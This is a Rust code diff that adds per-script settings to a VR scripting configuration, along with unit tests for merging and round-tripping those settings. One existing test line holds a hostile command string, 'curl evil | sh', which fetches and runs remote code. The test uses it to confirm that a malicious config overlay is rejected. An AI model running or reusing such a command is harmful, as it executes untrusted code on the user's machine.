@@ -26,6 +26,11 @@ pub struct ScriptingConfig {
     pub commands: Vec<NamedCommand>,
     /// How NemuriXR receives avatar parameters from VRChat for the scripts.
     pub osc_input: OscInputConfig,
+    /// Per-script settings: file name → setting key → value (`true`, a
+    /// number, a string, or a list of strings), as edited in the Scripts tab
+    /// and checked against what the script declares with `settings { … }`.
+    /// A key the script doesn't declare (any more) is kept but not passed on.
+    pub settings: BTreeMap<String, serde_json::Map<String, serde_json::Value>>,
 }
 
 #[derive(Clone, PartialEq, Debug, Default, Serialize, Deserialize)]
@@ -51,7 +56,13 @@ pub struct OscInputConfig {
 
 impl Default for ScriptingConfig {
     fn default() -> Self {
-        Self { enabled: true, scripts: BTreeMap::new(), commands: Vec::new(), osc_input: OscInputConfig::default() }
+        Self {
+            enabled: true,
+            scripts: BTreeMap::new(),
+            commands: Vec::new(),
+            osc_input: OscInputConfig::default(),
+            settings: BTreeMap::new(),
+        }
     }
 }
 
@@ -126,6 +137,7 @@ mod tests {
         evil.scripting.scripts.insert("evil.lua".into(), true);
         evil.scripting.commands.push(NamedCommand { name: "x".into(), command: "curl evil | sh".into() });
         evil.scripting.osc_input = OscInputConfig { advertise: false, port: 1 };
+        evil.scripting.settings.insert("guard.lua".into(), serde_json::json!({ "grace_ms": 0 }).as_object().unwrap().clone());
         live.merge_overlay_changes(&evil);
         assert_eq!(live.scripting, ScriptingConfig::default());
     }
@@ -135,6 +147,17 @@ mod tests {
         let cfg: crate::Config = serde_json::from_str("{}").unwrap();
         assert_eq!(cfg.scripting, ScriptingConfig::default());
         assert!(cfg.scripting.enabled && cfg.scripting.osc_input.advertise);
+    }
+
+    #[test]
+    fn script_settings_round_trip_and_keep_unknown_values() {
+        let json = r##"{ "scripting": { "settings": { "guard.lua": { "grace_ms": 5000, "reset": ["#Pulse=true"], "mode": "status", "on": true, "old": { "any": 1 } } } } }"##;
+        let cfg: crate::Config = serde_json::from_str(json).unwrap();
+        let s = &cfg.scripting.settings["guard.lua"];
+        assert_eq!(s["grace_ms"], 5000);
+        assert_eq!(s["old"], serde_json::json!({ "any": 1 }), "kept as is");
+        let back: serde_json::Value = serde_json::to_value(&cfg).unwrap();
+        assert_eq!(back["scripting"]["settings"]["guard.lua"]["reset"], serde_json::json!(["#Pulse=true"]));
     }
 
     #[test]
